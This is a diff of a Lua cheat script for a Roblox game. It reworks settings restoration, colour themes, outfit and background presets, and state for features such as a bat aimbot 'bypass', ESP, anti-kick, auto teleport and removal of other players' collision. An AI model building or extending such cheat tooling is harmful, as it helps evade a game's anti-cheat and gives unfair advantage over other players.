-			if Perf.batBypassSpeedBox then
-				Perf.batBypassSpeedBox.Text=tostring(State.batBypassSpeed)
-			end
-		end
-		if cfg.batBypassMode=="V1"or cfg.batBypassMode=="V2"or cfg.batBypassMode=="V3"then
-			BatBypass.mode=cfg.batBypassMode
-			State.batBypassMode=cfg.batBypassMode
-		end
-		if cfg.batBypassEnabled==true and BatBypass.mode~="V1"and not State.batAimbotToggled then
-			BatBypass.start()
-		else
-			BatBypass.refresh()
-		end
-	end)
-	restore("Infinite Jump",function()
-		State.infJumpEnabled=cfg.infJump==true
-		if UI.toggles.infJump then
-			UI.toggles.infJump(State.infJumpEnabled)
-		end
-	end)
-	restore("Anti Ragdoll",function()
-		State.antiRagdollEnabled=cfg.antiRagdoll==true
-		if UI.toggles.antiRagdoll then
-			UI.toggles.antiRagdoll(State.antiRagdollEnabled)
-		end
-		if State.antiRagdollEnabled then
-			AntiRagdoll.start()
-		else
-			AntiRagdoll.stop()
-		end
-	end)
-	restore("combat and visual toggles",function()
-		State.autoSwingEnabled=cfg.autoSwing~=false
-		State.autoCarryEnabled=cfg.autoCarry==true
-		if UI.toggles.autoCarry then
-			UI.toggles.autoCarry(State.autoCarryEnabled)
-		end
-		if Perf.setSwingVisual then
-			Perf.setSwingVisual(State.autoSwingEnabled)
-		end
-		State.potatoGraphicsEnabled=cfg.potatoGraphics==true
-		if Perf.setPotatoVisual then
-			Perf.setPotatoVisual(State.potatoGraphicsEnabled)
-		end
-		if State.potatoGraphicsEnabled then
-			Perf.enablePotato()
-		else
-			Perf.disablePotato()
-		end
-		State.antiLagEnabled=cfg.antiLag==true
-		if UI.toggles.antiLag then
-			UI.toggles.antiLag(State.antiLagEnabled)
-		end
-		if State.antiLagEnabled then
-			Perf.enableAntiLag()
-		else
-			Perf.disableAntiLag()
-		end
-		State.medusaCounterEnabled=cfg.medusaCounter==true
-		if UI.toggles.medusaCounter then
-			UI.toggles.medusaCounter(State.medusaCounterEnabled)
-		end
-		if State.medusaCounterEnabled then
-			Medusa.setup(LP.Character)
-		else
-			Medusa.stop()
-		end
-		State.batCounterEnabled=cfg.batCounter==true
-		if UI.toggles.batCounter then
-			UI.toggles.batCounter(State.batCounterEnabled)
-		end
-		if State.batCounterEnabled then
-			BatCounter.start()
-		else
-			BatCounter.stop()
-		end
-	end)
-	restore("Auto TP Down and speed modes",function()
-		State.autoTpDownEnabled=cfg.autoTpDown==true
-		if UI.toggles.autoTpDown then
-			UI.toggles.autoTpDown(State.autoTpDownEnabled)
-		end
-		if State.autoTpDownEnabled then
-			TpDown.startAuto()
-		else
-			TpDown.stopAuto()
-		end
-		local restoreLagCarry=cfg.lagguerSpeedEnabled==true
-		local restoreLagNormal=not restoreLagCarry and cfg.laggerEnabled==true
-		local restoreCarry=not restoreLagCarry and not restoreLagNormal and cfg.speedToggled==true
-		State.speedToggled=restoreCarry
-		State.laggerEnabled=restoreLagNormal
-		State.laggerCarryEnabled=restoreLagCarry
-		if UI.stack.carrySpeed then
-			UI.stack.carrySpeed.setOn(State.speedToggled)
-		end
-		if UI.stack.lagger then
-			UI.stack.lagger.setOn(State.laggerEnabled)
-		end
-		if UI.stack.lagguerSpeed then
-			UI.stack.lagguerSpeed.setOn(State.laggerCarryEnabled)
-		end
-		Speed.refreshLabel()
-	end)
-	restore("Sky Theme",function()
-		if type(cfg.skyTheme)=="string"and Sky.isValid(cfg.skyTheme)then
-			Sky.apply(cfg.skyTheme)
-			if UI.skyLabel then
-				UI.skyLabel.Text=displayModeName(Sky.current)
-			end
-		end
-	end)
-	restore("Anim Pack",function()
-		local pack=type(cfg.animPack)=="string"and cfg.animPack or"OFF"
-		if pack=="OFF"then
-			Anim.stop()
-		else
-			task.spawn(function()
-				task.wait(0.5)
-				pcall(Anim.start,pack)
-				Config.trySave(true)
-			end)
-		end
-	end)
-	local snapOk,snapshot=pcall(function()
-		return HttpService:JSONEncode(Config.build())
-	end)
-	if snapOk then
-		Config.lastSaved=snapshot
-	end
-	Config.loading=false
-	return true
+function CarrySystem:toggleSoftSteal() self:setSoftStealEnabled(not self.softStealEnabled) end
+function CarrySystem:isRunning() return self._heartbeatConn ~= nil end
+function CarrySystem:getCurrentSpeed() return self:getActiveSpeed() end
+
+local COLOR_THEMES = {
+    ["Gris"] = Color3.fromRGB(30, 30, 35),
+}
+
+currentColorTheme = "Gris"
+selectedColor = COLOR_THEMES["Gris"]
+
+function getThemeColor() return selectedColor end
+
+local _lastThemeUpdate = 0
+local _lastThemeColor = nil
+
+function applyColorTheme(themeName)
+    local color = COLOR_THEMES[themeName]
+    if not color then return end
+    currentColorTheme = themeName
+    selectedColor = color
+    updateAllUIThemeColors(color)
+    saveAllSettings()
 end
-local function setupChar(char)
-	task.wait(0.1)
-	local humanoid=char:WaitForChild("Humanoid",5)
-	local rootPart=char:WaitForChild("HumanoidRootPart",5)
-	if not humanoid or not rootPart then
-		return
-	end
-	if VelHook then
-		pcall(VelHook.hook,char)
-	end
-	local head=char:FindFirstChild("Head")
-	if head then
-		local oldBB=head:FindFirstChild("CleanHubBB")
-		if oldBB then
-			oldBB:Destroy()
-		end
-		local bb=Instance.new("BillboardGui",head)
-		bb.Name="CleanHubBB"
-		bb.Size=UDim2.new(0,200,0,58)
-		bb.StudsOffset=Vector3.new(0,2.5,0)
-		bb.AlwaysOnTop=true
-		local tagLbl=Instance.new("TextLabel",bb)
-		tagLbl.Name="CleanHubTag"
-		tagLbl.Size=UDim2.new(1,0,0,28)
-		tagLbl.Position=UDim2.new(0,0,0,0)
-		tagLbl.BackgroundTransparency=1
-		tagLbl.Text="/cleanhubb"
-		tagLbl.TextColor3=WHITE_PURE
-		tagLbl.Font=Enum.Font.GothamBlack
-		tagLbl.TextSize=22
-		tagLbl.TextStrokeTransparency=1
-		tagLbl.TextXAlignment=Enum.TextXAlignment.Center
-		tagLbl.TextYAlignment=Enum.TextYAlignment.Center
-		local tagGrad=Instance.new("UIGradient",tagLbl)
-		tagGrad.Name="TagGradient"
-		tagGrad.Rotation=90
-		tagGrad.Color=ColorSequence.new({
-			ColorSequenceKeypoint.new(0,Color3.fromRGB(255,60,72)),
-			ColorSequenceKeypoint.new(0.15,Color3.fromRGB(255,60,72)),
-			ColorSequenceKeypoint.new(0.9,Color3.fromRGB(120,0,14)),
-			ColorSequenceKeypoint.new(1,Color3.fromRGB(120,0,14)),
-		})
-		local tagRim=Instance.new("UIStroke",tagLbl)
-		tagRim.Name="TagRim"
-		tagRim.ApplyStrokeMode=Enum.ApplyStrokeMode.Contextual
-		tagRim.Color=Color3.fromRGB(0,0,0)
-		tagRim.Thickness=2
-		tagRim.Transparency=0
-		local speedBillLbl=Instance.new("TextLabel",bb)
-		speedBillLbl.Name="SpeedBillLbl"
-		speedBillLbl.Size=UDim2.new(1,0,0,28)
-		speedBillLbl.Position=UDim2.new(0,0,0,28)
-		speedBillLbl.BackgroundTransparency=1
-		speedBillLbl.Text="0.0"
-		speedBillLbl.TextColor3=WHITE_PURE
-		speedBillLbl.Font=Enum.Font.GothamBlack
-		speedBillLbl.TextSize=20
-		speedBillLbl.TextStrokeTransparency=1
-		speedBillLbl.TextXAlignment=Enum.TextXAlignment.Center
-		speedBillLbl.TextYAlignment=Enum.TextYAlignment.Center
-		local speedGrad=Instance.new("UIGradient",speedBillLbl)
-		speedGrad.Rotation=90
-		speedGrad.Color=ColorSequence.new(Color3.fromRGB(255,255,255),Color3.fromRGB(255,150,160))
-		local speedRim=Instance.new("UIStroke",speedBillLbl)
-		speedRim.ApplyStrokeMode=Enum.ApplyStrokeMode.Contextual
-		speedRim.Color=Color3.fromRGB(40,0,6)
-		speedRim.Thickness=1.6
-		Theme.paint(bb)
-	end
-	AntiRagdoll.stop()
-	if State.antiRagdollEnabled then
-		task.wait(0.5)
-		AntiRagdoll.start()
-	end
-	if State.medusaCounterEnabled then
-		Medusa.setup(char)
-	end
-	if State.batAimbotToggled then
-		Aimbot.stop()
-		task.wait(0.2)
-		pcall(Aimbot.start)
-	end
-	if State.batCounterEnabled then
-		task.wait(0.3)
-		BatCounter.start()
-	end
-	if State.autoTpDownEnabled then
-		task.wait(0.3)
-		TpDown.startAuto()
-	end
+
+function updateAllUIThemeColors(color)
+    local now = _tick()
+    if color == _lastThemeColor and now - _lastThemeUpdate < 0.1 then return end
+    _lastThemeUpdate = now
+    _lastThemeColor = color
+
+    if progressFill then
+        progressFill.BackgroundColor3 = Color3.fromRGB(210, 210, 220)
+        local fs = progressFill:FindFirstChild("FillStroke")
+        if fs then fs.Color = Color3.fromRGB(210, 210, 220) end
+        local grad = progressFill:FindFirstChildOfClass("UIGradient")
+        if grad then
+            grad.Color = ColorSequence.new({
+                ColorSequenceKeypoint.new(0.00, Color3.fromRGB(150, 150, 160)),
+                ColorSequenceKeypoint.new(0.50, Color3.fromRGB(210, 210, 220)),
+                ColorSequenceKeypoint.new(1.00, Color3.fromRGB(230, 230, 235)),
+            })
+        end
+    end
+    if pbFrame then
+        local pr = pbFrame:FindFirstChild("ProgressRow")
+        if pr then
+            local fr = pr:FindFirstChild("FillRegion")
+            if fr then
+                local s = fr:FindFirstChild("FillRegionStroke")
+                if s then s.Color = Color3.fromRGB(210, 210, 220) end
+            end
+        end
+        local discordLabel = pbFrame:FindFirstChild("DiscordLabel")
+        if discordLabel then discordLabel.TextColor3 = Color3.fromRGB(210, 210, 220) end
+        local fpsNeon = pbFrame:FindFirstChild("FPSNeon")
+        if fpsNeon then fpsNeon.TextColor3 = Color3.fromRGB(210, 210, 220) end
+    end
+    local function searchAndUpdateText(parent)
+        for _, child in ipairs(parent:GetDescendants()) do
+            if child:IsA("TextLabel") then
+                if child.Text:find("discord.gg") or child.Text:find("Spd:") or child.Name == "DiscordText" or
+                   child.Name == "FictionHubSpeedIndicator" or child.Text:find("FPS") or child.Text:find("speed") then
+                    child.TextColor3 = Color3.fromRGB(210, 210, 220)
+                end
+            end
+            if child:IsA("UIStroke") then
+                if child.Color == Color3.fromRGB(95, 95, 105) or child.Color == Color3.fromRGB(180, 180, 190) then child.Color = color end
+            end
+        end
+    end
+    if gui then searchAndUpdateText(gui) end
+    if tpBatFloatingButton then
+        paintFloatingBtn(tpBatFloatingButton:FindFirstChild("Frame"), batDesyncTpEnabled)
+    end
+    if batV2FloatingButton then
+        paintFloatingBtn(batV2FloatingButton:FindFirstChild("Frame"), autoBatV2Enabled)
+    end
+    for _, tab in ipairs(tabButtons or {}) do
+        if tab.TextColor3 == Color3.fromRGB(180, 180, 190) or tab.TextColor3 == Color3.fromRGB(95, 95, 105) then tab.TextColor3 = color end
+    end
+    for _, hl in pairs(espHighlightCache) do
+        if hl then hl.FillColor = color; hl.OutlineColor = color end
+    end
+    for _, lines in pairs(espTracerCache) do
+        if lines then
+            for _, ln in ipairs(lines) do
+                if ln then ln.Color = color end
+            end
+        end
+    end
+    for _, bb in pairs(espBillboardCache) do
+        if bb then
+            local img = bb:FindFirstChildOfClass("ImageLabel")
+            if img then
+                local stroke = img:FindFirstChildOfClass("UIStroke")
+                if stroke then stroke.Color = color end
+            end
+        end
+    end
+    if main then
+        local titleFrame = main:FindFirstChild("TitleFrame")
+        if titleFrame then
+            for _, child in ipairs(titleFrame:GetDescendants()) do
+                if child:IsA("UIStroke") and (child.Color == Color3.fromRGB(95, 95, 105) or child.Color == Color3.fromRGB(180, 180, 190)) then
+                    child.Color = color
+                end
+            end
+        end
+    end
+    if miniBtn then
+        miniBtn.TextColor3 = Color3.fromRGB(210, 210, 220)
+    end
+
+    local pGui = LP:FindFirstChild("PlayerGui")
+    if pGui then
+        local bb = pGui:FindFirstChild("RagCountdownBillboard")
+        if bb then
+            local lbl = bb:FindFirstChildOfClass("TextLabel")
+            if lbl then
+                lbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+                local grad = lbl:FindFirstChildOfClass("UIGradient")
+                if grad then
+                    grad.Color = ColorSequence.new({
+                        ColorSequenceKeypoint.new(0, Color3.fromRGB(200, 200, 210)),
+                        ColorSequenceKeypoint.new(0.3, Color3.new(1, 1, 1)),
+                        ColorSequenceKeypoint.new(0.5, Color3.new(1, 1, 1)),
+                        ColorSequenceKeypoint.new(0.7, Color3.new(1, 1, 1)),
+                        ColorSequenceKeypoint.new(1, Color3.fromRGB(200, 200, 210)),
+                    })
+                end
+            end
+        end
+    end
+
+    if MobilePanel then
+        local container = MobilePanel:FindFirstChild("FloatingPanel")
+        if container then
+            local btnContainer = container:FindFirstChild("ButtonsContainer")
+            if btnContainer then
+                for _, btn in ipairs(btnContainer:GetChildren()) do
+                    if btn:IsA("TextButton") and btn:FindFirstChild("BtnGrad") then
+                        paintFloatingBtn(btn, btn:GetAttribute("MobActive") == true)
+                    end
+                end
+            end
+        end
+    end
 end
-RunService.Stepped:Connect(function()
-	for _,player in ipairs(Players:GetPlayers())do
-		if player~=LP and player.Character then
-			for _,descendant in ipairs(player.Character:GetDescendants())do
-				if descendant:IsA("BasePart")then
-					descendant.CanCollide=false
-				end
-			end
-		end
-	end
+
+-- ═══════════════════════════════════════════════════════════════
+-- OUTFITS
+-- ═══════════════════════════════════════════════════════════════
+local ECLIPSE_SKIN_PRESETS = {
+    V1 = { shirt = 74707712629633, pants = 12405320750, hair = 140188532534398 },
+    V2 = { shirt = 101796619834594, pants = 18975891159, hair = 115520061093937 },
+    V3 = { shirt = 18552805597,   pants = 5414143509,  hair = 84008082880128  },
+}
+
+local function eclipseAssetUrl(id)
+    return "http://www.roblox.com/asset/?id=" .. tostring(id)
+end
+
+local TAG = "LocalOutfit_"
+
+local function loadObjects(id)
+    local ok, res = pcall(function()
+        return game:GetObjects("rbxassetid://" .. tostring(id))
+    end)
+    if ok and typeof(res) == "table" and #res > 0 then return res end
+    ok, res = pcall(function()
+        return game:GetService("InsertService"):LoadAsset(id)
+    end)
+    if ok and res then return { res } end
+    return nil
+end
+
+local function collectParts(objs)
+    local out = {}
+    for _, o in ipairs(objs) do
+        if o:IsA("BasePart") then out[#out + 1] = o end
+        for _, d in ipairs(o:GetDescendants()) do
+            if d:IsA("BasePart") then out[#out + 1] = d end
+        end
+    end
+    return out
+end
+
+local function findAtt(char, name)
+    for _, p in ipairs(char:GetDescendants()) do
+        if p:IsA("Attachment") and p.Name == name and p.Parent:IsA("BasePart") then
+            return p
+        end
+    end
+end
+
+local function applyNoOutfit(char)
+    if not char then char = LP.Character end
+    if not char then return end
+    for _, d in ipairs(char:GetChildren()) do
+        if d.Name:sub(1, #TAG) == TAG then pcall(function() d:Destroy() end) end
+    end
+    local oldAcc = char:FindFirstChild("AuFfitAccessory")
+    if oldAcc then pcall(function() oldAcc:Destroy() end) end
+    local oldKorblox = char:FindFirstChild("Korblox_RightLeg")
+    if oldKorblox then pcall(function() oldKorblox:Destroy() end) end
+    for _, d in ipairs(char:GetChildren()) do
+        if d:IsA("CharacterMesh") and d.BodyPart == Enum.BodyPart.Head then
+            pcall(function() d:Destroy() end)
+        end
+    end
+    local head = char:FindFirstChild("Head")
+    if head then
+        head.Transparency = 0
+        head.CanCollide = true
+        head.LocalTransparencyModifier = 0
+        local face = head:FindFirstChild("face")
+        if face then face.Transparency = 0 end
+        local sm = head:FindFirstChildWhichIsA("SpecialMesh")
+        if sm then pcall(function() sm:Destroy() end) end
+    end
+    pcall(function()
+        local neck = char:FindFirstChild("Neck")
+        if neck then neck.Enabled = true end
+    end)
+    for _, partName in ipairs({"RightUpperLeg", "RightLowerLeg", "RightFoot"}) do
+        local limb = char:FindFirstChild(partName)
+        if limb then limb.Transparency = 0 end
+    end
+    local shirt = char:FindFirstChildWhichIsA("Shirt")
+    if shirt then pcall(function() shirt:Destroy() end) end
+    local pants = char:FindFirstChildWhichIsA("Pants")
+    if pants then pcall(function() pants:Destroy() end) end
+    for _, a in ipairs(char:GetChildren()) do
+        if a:IsA("Accessory") then
+            local h = a:FindFirstChild("Handle")
+            if h then h.Transparency = 0 end
+        end
+    end
+end
+
+local OUTFITS = {
+    {
+        accessory = 10159600649,
+        offset = _V3new(0, 1, -0.2),
+        shirt = "http://www.roblox.com/asset/?id=9683332638",
+        pants = "http://www.roblox.com/asset/?id=93182020184041",
+        headMesh = "http://www.roblox.com/asset/?id=134079402",
+        headTexture = "http://www.roblox.com/asset/?id=133940918 ",
+        korblox = "none",
+        label = "Outfit 1",
+        headlessKorblox = true,
+    },
+    {
+        accessory = 1744060292,
+        offset = _V3new(0, 1.3, -0.2),
+        shirt = "http://www.roblox.com/asset/?id=9683332638",
+        pants = "http://www.roblox.com/asset/?id=93182020184041",
+        headMesh = "http://www.roblox.com/asset/?id=134079402",
+        headTexture = "http://www.roblox.com/asset/?id=133940918 ",
+        korblox = "none",
+        label = "Outfit 2",
+        headlessKorblox = true,
+    },
+    {
+        accessory = 121097973925756,
+        offset = _V3new(0, 0.9, 0),
+        shirt = eclipseAssetUrl(ECLIPSE_SKIN_PRESETS.V1.shirt),
+        pants = eclipseAssetUrl(ECLIPSE_SKIN_PRESETS.V1.pants),
+        headMesh = "http://www.roblox.com/asset/?id=134079402",
+        headTexture = "http://www.roblox.com/asset/?id=133940918",
+        korblox = "none",
+        label = "Eclipse V1",
+        headlessKorblox = true,
+    },
+    {
+        accessory = 10159600649,
+        offset = _V3new(0, 1, -0.2),
+        shirt = eclipseAssetUrl(ECLIPSE_SKIN_PRESETS.V2.shirt),
+        pants = eclipseAssetUrl(ECLIPSE_SKIN_PRESETS.V2.pants),
+        headMesh = "http://www.roblox.com/asset/?id=134079402",
+        headTexture = "http://www.roblox.com/asset/?id=133940918",
+        korblox = "none",
+        label = "Eclipse V2",
+        headlessKorblox = true,
+    },
+    {
+        accessory = 1744060292,
+        offset = _V3new(0, 1.3, -0.2),
+        shirt = eclipseAssetUrl(ECLIPSE_SKIN_PRESETS.V3.shirt),
+        pants = eclipseAssetUrl(ECLIPSE_SKIN_PRESETS.V3.pants),
+        headMesh = "http://www.roblox.com/asset/?id=134079402",
+        headTexture = "http://www.roblox.com/asset/?id=133940918",
+        korblox = "none",
+        label = "Eclipse V3",
+        headlessKorblox = true,
+    },
+    {
+        label = "NO",
+        customApply = applyNoOutfit,
+    },
+}
+local currentOutfitIndex = 1
+local outfitSelectorLabel = nil
+
+BACKGROUND_IMAGES = {
+    { label = "Off",  id = nil },
+    { label = "BG 1",  id = "rbxassetid://77785523954153" },
+    { label = "BG 2",  id = "rbxassetid://122815453745063" },
+    { label = "BG 3",  id = "rbxassetid://77581705786454" },
+    { label = "BG 4",  id = "rbxassetid://86508089972764" },
+    { label = "BG 5",  id = "rbxassetid://99747773532595" },
+    { label = "BG 6",  id = "rbxassetid://139362780018712" },
+    { label = "BG 7",  id = "rbxassetid://81570223894096" },
+    { label = "BG 8",  id = "rbxassetid://94047991986188" },
+    { label = "BG 9",  id = "rbxassetid://118783198922289" },
+    { label = "BG 10", id = "rbxassetid://101833990704596" },
+    { label = "BG 11", id = "rbxassetid://109527418380162" },
+}
+backgroundSelectorLabel = nil
+backgroundImage = nil
+backgroundImagePB = nil
+
+function applyBackground(index)
+    backgroundIndex = _clamp(index or 1, 1, #BACKGROUND_IMAGES)
+    local cfg = BACKGROUND_IMAGES[backgroundIndex]
+    if not cfg then return end
+    local targetImg = cfg.id or ""
+    local targetTrans = cfg.id and backgroundImageTransparency or 1
+    if backgroundImage and backgroundImage.Parent then
+        backgroundImage.Image = targetImg
+        backgroundImage.ImageTransparency = targetTrans
+    end
+    if backgroundImagePB and backgroundImagePB.Parent then
+        backgroundImagePB.Image = targetImg
+        backgroundImagePB.ImageTransparency = targetImg ~= "" and math.min(targetTrans + 0.15, 1) or 1
+    end
+    if backgroundSelectorLabel then
+        backgroundSelectorLabel.Text = cfg.label
+    end
+end
+
+local function loadObjectsStd(id)
+    local ok, res = pcall(function() return game:GetObjects("rbxassetid://" .. tostring(id)) end)
+    if ok and typeof(res) == "table" and #res > 0 then return res end
+    ok, res = pcall(function() return game:GetService("InsertService"):LoadAsset(id) end)
+    if ok and res then return {res} end
+    return nil
+end
+
+local function applyHeadlessKorblox(char)
+    if not char then return end
+    pcall(function() LP.CharacterAvatarType = Enum.AvatarType.R6 end)
+    local head = char:FindFirstChild("Head")
+    if head then
+        head.Transparency = 1
+        head.CanCollide = false
+        head.LocalTransparencyModifier = 1
+        local face = head:FindFirstChild("face")
+        if face then face.Transparency = 1 end
+    end
+    pcall(function()
+        local neck = char:FindFirstChild("Neck")
+        if neck then neck.Enabled = false end
+    end)
+    for _, v in pairs(char:GetChildren()) do
+        if v:IsA("Accessory") then
+            local w = v:FindFirstChildWhichIsA("Weld") or v:FindFirstChildWhichIsA("WeldConstraint") or v:FindFirstChildWhichIsA("Motor6D")
+            if w then
+                local p0, p1 = w.Part0, w.Part1
+                if (p0 and p0.Name == "Head") or (p1 and p1.Name == "Head") then
+                    v.Parent = nil
+                end
+            end
+        end
+    end
+    local rightLegConfig = {
+        id = "rbxassetid://139607718",
+        targetBodyPart = "RightUpperLeg",
+        partsToHide = {"RightUpperLeg", "RightLowerLeg", "RightFoot"},
+        scale = _V3new(1, 1, 1),
+        offset = _CFnew(0, 0, 0)
+    }
+    local targetPart = char:FindFirstChild(rightLegConfig.targetBodyPart)
+    if targetPart then
+        local oldAsset = char:FindFirstChild("Korblox_RightLeg")
+        if oldAsset then oldAsset:Destroy() end
+        for _, partName in ipairs(rightLegConfig.partsToHide) do
+            local limb = char:FindFirstChild(partName)
+            if limb and limb:IsA("BasePart") then limb.Transparency = 1 end
+        end
+        local success, objects = pcall(function() return game:GetObjects(rightLegConfig.id) end)
+        if success and objects and #objects > 0 then
+            local assetModel = objects[1]
+            assetModel.Name = "Korblox_RightLeg"
+            local mainMesh = assetModel:IsA("BasePart") and assetModel or assetModel:FindFirstChildWhichIsA("BasePart", true)
+            if mainMesh then
+                mainMesh.Size = mainMesh.Size * rightLegConfig.scale
+                mainMesh.CanCollide = false
+                mainMesh.CFrame = targetPart.CFrame * rightLegConfig.offset
+                local weld = Instance.new("WeldConstraint")
+                weld.Part0 = targetPart
+                weld.Part1 = mainMesh
+                weld.Parent = mainMesh
+                assetModel.Parent = char
+            end
+        end
+    end
+end
+
+function applyOutfitByIndex(index)
+    local cfg = OUTFITS[index]
+    if not cfg then return end
+    local char = LP.Character
+    if not char then return end
+    if cfg.customApply then
+        cfg.customApply(char)
+        if outfitSelectorLabel then outfitSelectorLabel.Text = cfg.label end
+        return
+    end
+    char:WaitForChild("Head", 5)
+    local head = char:FindFirstChild("Head")
+    if not head then return end
+    for _, d in ipairs(char:GetChildren()) do
+        if d:IsA("CharacterMesh") and d.BodyPart == Enum.BodyPart.Head then
+            pcall(function() d:Destroy() end)
+        end
+    end
+    local done = false
+    if head:IsA("MeshPart") then
+        done = pcall(function()
+            head.MeshId = cfg.headMesh
+            if cfg.headTexture then head.TextureID = cfg.headTexture end
+        end)
+    end
+    if not done then
+        local sm = head:FindFirstChildWhichIsA("SpecialMesh") or Instance.new("SpecialMesh")
+        sm.Parent = head
+        sm.MeshType = Enum.MeshType.FileMesh
+        sm.MeshId = cfg.headMesh
+        sm.TextureId = cfg.headTexture or ""
+    end
+    if cfg.shirt then
+        local s = char:FindFirstChildWhichIsA("Shirt") or Instance.new("Shirt")
+        s.Name = "Shirt"
+        s.ShirtTemplate = cfg.shirt
+        s.Parent = char
+    end
+    if cfg.pants then
+        local p = char:FindFirstChildWhichIsA("Pants") or Instance.new("Pants")
+        p.Name = "Pants"
+        p.PantsTemplate = cfg.pants
+        p.Parent = char
+    end
+    local old = char:FindFirstChild("AuFfitAccessory")
+    if old then old:Destroy() end
+    if cfg.accessory and head then
+        local objs = loadObjectsStd(cfg.accessory)
+        if objs then
+            local handle
+            for _, o in ipairs(objs) do
+                if o:IsA("BasePart") then handle = o; break end
+                local f = o:FindFirstChildWhichIsA("BasePart", true)
+                if f then handle = f; break end
+            end
+            if handle then
+                local h = handle:Clone()
+                h.Name = "AuFfitAccessory"
+                h.CanCollide = false
+                h.Anchored = false
+                h.Massless = true
+                h.Parent = char
+                local weld = Instance.new("Weld")
+                weld.Part0 = head
+                weld.Part1 = h
+                weld.C0 = _CFnew(cfg.offset)
+                weld.Parent = h
+            end
+            for _, o in ipairs(objs) do pcall(function() o:Destroy() end) end
+        end
+    end
+    if cfg.headlessKorblox then
+        applyHeadlessKorblox(char)
+    else
+        if char then
+            local head2 = char:FindFirstChild("Head")
+            if head2 then
+                head2.Transparency = 0
+                head2.CanCollide = true
+                head2.LocalTransparencyModifier = 0
+                local face2 = head2:FindFirstChild("face")
+                if face2 then face2.Transparency = 0 end
+            end
+            pcall(function()
+                local neck = char:FindFirstChild("Neck")
+                if neck then neck.Enabled = true end
+            end)
+            for _, partName in ipairs({"RightUpperLeg", "RightLowerLeg", "RightFoot"}) do
+                local limb = char:FindFirstChild(partName)
+                if limb then limb.Transparency = 0 end
+            end
+            local oldKorblox = char:FindFirstChild("Korblox_RightLeg")
+            if oldKorblox then oldKorblox:Destroy() end
+        end
+    end
+    if outfitSelectorLabel then outfitSelectorLabel.Text = cfg.label end
+end
+
+speedMode = false
+antiRagdollMode = "off"
+antiDieEnabled = false
+antiFlingEnabled = false
+jumpEnabled = false
+laggerToggled = false
+laggerCarryToggled = false
+medusaCounterEnabled = false
+batCounterEnabled = false
+unwalkEnabled = false
+autoLeftEnabled = false
+autoRightEnabled = false
+autoBatEnabled = false
+dropMode = 1
+antiLagEnabled = false
+removeAccessoriesEnabled = false
+stretchEnabled = false
+stretchFOV = 120
+uiLocked = true
+editModeEnabled = false
+uiScaleValue = 78
+espEnabled = false
+
+antiKickEnabled = false
+setSafeModeVisual = nil
+
+mirrorTPDownEnabled = false
+mirrorTPDownSetVisual = nil
+
+infJumpEnabled = false
+infJumpMode    = "HOLD"
+
+bodyLockEnabled = false
+bodyLockRange = 20
+bodyLockRangeBox = nil
+_bodyLockConn = nil
+_blSuppressCount = 0
+_blWasEnabled = false
+_blRestoreTimer = nil
+_blSmoothRestore = false
+
+savedProgressBarPos = nil
+savedButtonPositions = {}
+savedMobilePanelPos = nil
+tpBatFloatingPos = nil
+batV2FloatingPos = nil
+instaResetFloatingPos = nil
+instaResetFloatingButton = nil
+
+neonWeatherEnabled = false
+skyTheme = "Off"
+skySelectorLabel = nil
+_originalLighting = nil
+setNeonWeatherVisual = nil
+
+currentAnimPack = "Off"
+originalTryardAnims = nil
+tryardHeartbeatConn = nil
+animSelectorLabel = nil
+
+-- ═══════════════════════════════════════════════════════════════
+-- BAT BYPASS (antes Anti Bypass Aimbot) — Persecución con predicción de ping
+-- ═══════════════════════════════════════════════════════════════
+autoBatV2Enabled      = false
+autoBatV2SetVisual    = nil
+
+selectedAimbotMode    = "Normal"
+autoSwingEnabled      = false
+
+_G.AceAntiBypassAimbotSpeed       = _G.AceAntiBypassAimbotSpeed or 60
+_G.AceAntiBypassLaggerAimbotSpeed = _G.AceAntiBypassLaggerAimbotSpeed or 40
+_G.AceAntiBypassAimbotOn          = _G.AceAntiBypassAimbotOn or false
+_G.AceNormalAimbotOn              = _G.AceNormalAimbotOn or false
+_G.AceCurrentSpeedMode            = _G.AceCurrentSpeedMode or "Normal"
+
+_G.AceAntiBypassAimbot = _G.AceAntiBypassAimbot or {
+    conn           = nil,
+    swingCooldown  = false,
+    prevAutoRotate = nil,
+}
+
+_G.AceAntiBypassSlapList = _G.AceAntiBypassSlapList or {
+    "Bat", "Slap", "Iron Slap", "Gold Slap", "Diamond Slap",
+    "Emerald Slap", "Ruby Slap", "Dark Matter Slap",
+    "Flame Slap", "Nuclear Slap", "Galaxy Slap", "Glitched Slap"
+}
+
+_G.AceSafeModeTryStart      = _G.AceSafeModeTryStart      or _G.AmbitiousSafeModeTryStart
+_G.AceStopAutoTPForAction   = _G.AceStopAutoTPForAction   or function()
+    if batDesyncTpEnabled and type(stopBatDesyncTp) == "function" then
+        stopBatDesyncTp()
+    end
+end
+_G.AceStopNormalAimbot      = _G.AceStopNormalAimbot      or function()
+    if autoBatEnabled and type(disableAutoBat) == "function" then
+        disableAutoBat()
+    end
+end
+
+useCarrySystem = false
+lastMoveDir = _V3zero
+
+-- TP Bat legacy vars (compat)
+tpBatVersion = 1
+tpBatVersionLabel = nil
+tpBatVersionPill = nil
+tpBatDistanceBox = nil
+_G.__tpBatV2Distance = 8
+
+local CoreGui = game:GetService("CoreGui")
+
+katanaSkinEnabled = false
+
+local KatanaSkin = (function()
+    local Players       = game:GetService("Players")
+    local InsertService = game:GetService("InsertService")
+    local Lighting2     = game:GetService("Lighting")
+    local ReplicatedStorage2 = game:GetService("ReplicatedStorage")
+    local LocalPlayer   = Players.LocalPlayer
+
+    local KC = {
+        red  = Color3.new(0.784314, 0, 0),
+        red2 = Color3.new(1, 0.392157, 0.392157),
+        gold = Color3.new(1, 0.72549, 0.196078),
+    }
+
+    local State = {
+        Skin = "KATANA",
+        SkinOrder = { "KATANA", "NONE" },
+        LastBat = nil,
+        LastAppliedSkin = nil,
+        OriginalKatanaTemplate = nil,
+        ExactTemplates = {},
+        ExactTemplateSearched = {},
+        ExactAssetIds = { KATANA = "" },
+        Original = {},
+    }
+
+    local function findBatForKatanaSkin()
+        local char = LocalPlayer.Character
+        if char then
+            local t = char:FindFirstChild("Bat")
+            if t and t:IsA("Tool") then return t end
+        end
+        local bp = LocalPlayer:FindFirstChildOfClass("Backpack")
+        if bp then
+            local t = bp:FindFirstChild("Bat")
+            if t and t:IsA("Tool") then return t end
+        end
+        return nil
+    end
+
+    local function setPartSafe(part)
+        if not part or not part:IsA("BasePart") then return end
+        part.Anchored    = false
+        part.CanCollide  = false
+        part.CanTouch    = false
+        part.CanQuery    = false
+        part.Massless    = true
+    end
+
+    local function weldToHandle(part, handle)
